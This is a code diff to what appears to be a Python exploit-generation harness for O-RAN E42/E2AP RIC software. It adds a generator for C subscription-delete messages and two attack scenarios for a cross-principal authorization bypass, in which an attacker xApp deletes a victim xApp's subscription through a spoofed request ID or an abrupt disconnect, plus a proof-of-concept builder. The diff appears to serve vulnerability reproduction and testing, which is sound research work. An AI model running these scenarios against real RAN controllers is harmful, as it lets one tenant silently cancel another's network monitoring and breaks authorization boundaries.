@@ -207,6 +207,7 @@ C_PREAMBLE = textwrap.dedent("""\
     #include "E42setupRequest.h"
     #include "E42setupResponse.h"
     #include "E42RICsubscriptionRequest.h"
+    #include "E42RICsubscriptionDeleteRequest.h"
     #include "XAPP-ID.h"
     #include "GlobalE2node-ID.h"
     #include "GlobalE2node-gNB-ID.h"
@@ -465,6 +466,64 @@ def _gen_disconnect(env: SessionEnv, *, abrupt: bool = True) -> str:
     """)
 
 
+def _gen_delete(env: SessionEnv, *,
+                target_ric_req: str = "",
+                ran_func_id: int = 148) -> str:
+    """Generate C code for E42 RIC Subscription Delete Request.
+
+    Args:
+        target_ric_req: C expression for the ric_req_id to delete. Defaults to
+            the env's own ``ric_req_id`` variable (normal case). For cross-
+            principal attacks the caller may pass a literal or another session's
+            variable — the iApp's flawed ownership check does not verify the
+            (xapp_id, ric_req_id) binding.
+        ran_func_id: RAN function ID (default 148 = KPM).
+    """
+    fd = env.cvar("sctp_fd")
+    xapp = env.cvar("xapp_id")
+    rr = target_ric_req if target_ric_req else env.cvar("ric_req_id")
+    env.state = E42State.ASSOCIATED
+    return textwrap.dedent(f"""\
+        /* ACTION: delete (E42 RIC Subscription Delete Request, proc=16) */
+        {{
+            E2AP_PDU_t pdu;
+            memset(&pdu, 0, sizeof(pdu));
+            pdu.present = E2AP_PDU_PR_initiatingMessage;
+            pdu.choice.initiatingMessage = calloc(1, sizeof(InitiatingMessage_t));
+            InitiatingMessage_t *im = pdu.choice.initiatingMessage;
+            im->procedureCode = 16;
+            im->criticality = 0;
+            im->value.present = InitiatingMessage__value_PR_E42RICsubscriptionDeleteRequest;
+            E42RICsubscriptionDeleteRequest_t *out = &im->value.choice.E42RICsubscriptionDeleteRequest;
+
+            E42RICsubscriptionDeleteRequest_IEs_t *ie_xapp = calloc(1, sizeof(*ie_xapp));
+            ie_xapp->id = 62; ie_xapp->criticality = 0;
+            ie_xapp->value.present = E42RICsubscriptionDeleteRequest_IEs__value_PR_XAPP_ID;
+            ie_xapp->value.choice.XAPP_ID = {xapp};
+            ASN_SEQUENCE_ADD(&out->protocolIEs.list, ie_xapp);
+
+            E42RICsubscriptionDeleteRequest_IEs_t *ie_ric = calloc(1, sizeof(*ie_ric));
+            ie_ric->id = 29; ie_ric->criticality = 0;
+            ie_ric->value.present = E42RICsubscriptionDeleteRequest_IEs__value_PR_RICrequestID;
+            ie_ric->value.choice.RICrequestID.ricRequestorID = {rr};
+            ie_ric->value.choice.RICrequestID.ricInstanceID = 0;
+            ASN_SEQUENCE_ADD(&out->protocolIEs.list, ie_ric);
+
+            E42RICsubscriptionDeleteRequest_IEs_t *ie_ran = calloc(1, sizeof(*ie_ran));
+            ie_ran->id = 5; ie_ran->criticality = 0;
+            ie_ran->value.present = E42RICsubscriptionDeleteRequest_IEs__value_PR_RANfunctionID;
+            ie_ran->value.choice.RANfunctionID = {ran_func_id};
+            ASN_SEQUENCE_ADD(&out->protocolIEs.list, ie_ran);
+
+            if (send_pdu({fd}, &pdu) <= 0) printf("[session] Delete send failed.\\n");
+            ASN_STRUCT_FREE_CONTENTS_ONLY(asn_DEF_E2AP_PDU, &pdu);
+            printf("[session] Subscription delete sent (xapp=%ld, ric_req={rr}, func={ran_func_id}).\\n", (long){xapp});
+        }}
+        usleep(2000000);
+
+    """)
+
+
 def _gen_reconnect(env: SessionEnv) -> str:
     code = _gen_connect(env)
     return code.replace("/* ACTION: connect */", "/* ACTION: reconnect */")
@@ -480,6 +539,7 @@ _GENERATORS = {
     "connect": lambda env, **kw: _gen_connect(env),
     "setup": lambda env, **kw: _gen_setup(env),
     "subscribe": _gen_subscribe,
+    "delete": _gen_delete,
     "disconnect": _gen_disconnect,
     "reconnect": lambda env, **kw: _gen_reconnect(env),
     "sleep": _gen_sleep,
@@ -508,6 +568,8 @@ class AttackScenario:
     steps: list[ScenarioStep]
     oracle: str = "crash"           # crash | measurement | noninterference
     need_agent: bool = True
+    needs_victim: bool = False      # MINO: start victim xApp as background process
+    victim_duration: int = 35       # victim xApp run duration (seconds)
     # Optional check block: C code appended after all steps.
     # May reference any C variable the steps produced.
     check_c: str = ""
@@ -566,6 +628,56 @@ SCENARIO_37234 = AttackScenario(
             printf("@@NOT_CONFIRMED: unexpected xapp_id2=%ld < xapp_id=%ld@@\\n",
                    xapp_id2, xapp_id);
         }
+    """),
+)
+
+SCENARIO_37233 = AttackScenario(
+    name="37233_cross_principal_delete",
+    description="Cross-principal authorization bypass via abrupt disconnect cleanup",
+    oracle="noninterference",
+    need_agent=True,
+    needs_victim=True,
+    victim_duration=35,
+    steps=[
+        ScenarioStep("connect", description="Attacker: open SCTP to iApp"),
+        ScenarioStep("setup", description="Attacker: register as xApp, get xapp_id"),
+        ScenarioStep("subscribe", params={"e2_node_valid": True},
+                     description="Attacker: subscribe with ric_req=1 (same as victim)"),
+        ScenarioStep("sleep", params={"seconds": 2.0},
+                     description="Wait for subscription to establish"),
+        ScenarioStep("disconnect", params={"abrupt": True},
+                     description="Attacker: abrupt disconnect triggers cleanup bug"),
+    ],
+    check_c=textwrap.dedent("""\
+        printf("@@ATTACKER_COMPLETE xapp=%ld ric_req=%ld@@\\n",
+               xapp_id, ric_req_id);
+    """),
+)
+
+SCENARIO_37233_EXPLICIT = AttackScenario(
+    name="37233_explicit_delete",
+    description="Cross-principal authorization bypass via explicit delete request",
+    oracle="noninterference",
+    need_agent=True,
+    needs_victim=True,
+    victim_duration=35,
+    steps=[
+        ScenarioStep("connect", description="Attacker: open SCTP to iApp"),
+        ScenarioStep("setup", description="Attacker: register as xApp, get xapp_id"),
+        ScenarioStep("subscribe", params={"e2_node_valid": True},
+                     description="Attacker: subscribe with ric_req=1 (same as victim)"),
+        ScenarioStep("sleep", params={"seconds": 2.0},
+                     description="Wait for subscription to establish"),
+        ScenarioStep("delete",
+                     description="Attacker: explicit delete ric_req=1 (second path)"),
+        ScenarioStep("sleep", params={"seconds": 1.0},
+                     description="Wait for delete to propagate"),
+        ScenarioStep("disconnect", params={"abrupt": False},
+                     description="Attacker: graceful disconnect"),
+    ],
+    check_c=textwrap.dedent("""\
+        printf("@@ATTACKER_COMPLETE xapp=%ld ric_req=%ld@@\\n",
+               xapp_id, ric_req_id);
     """),
 )
 
@@ -649,6 +761,16 @@ def build_37226() -> str:
 def build_37234() -> str:
     """CVE-37234 PoC via the generic session library."""
     return build_scenario(SCENARIO_37234)
+
+
+def build_37233() -> str:
+    """CVE-37233 attacker PoC via the generic session library.
+
+    Returns only the attacker's C code (connect→setup→subscribe→delete).
+    The victim xApp (KPM monitor) and differential measurement are handled
+    by the MINO orchestration layer in run_scenario / run_mino.
+    """
+    return build_scenario(SCENARIO_37233)
 
 
 def plan_and_build(
